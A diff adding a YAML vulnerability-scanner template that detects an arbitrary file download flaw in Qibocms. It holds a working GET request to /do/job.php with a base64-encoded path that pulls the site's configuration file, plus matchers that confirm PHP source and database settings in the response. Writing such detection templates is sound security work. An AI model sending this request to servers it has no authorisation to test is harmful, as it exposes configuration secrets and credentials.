@@ -1,0 +1,28 @@
+id: qibocms-file-download
+info:
+  name: Qibocms - Arbitrary File Download
+  severity: high
+  tags:
+  - qibocms
+  - lfr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/do/job.php?job=download&url=ZGF0YS9jb25maWcucGg8'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <?php
+    - $webdb
+  - type: word
+    part: header
+    condition: or
+    words:
+    - filename=config
+  - type: status
+    status:
+    - 200
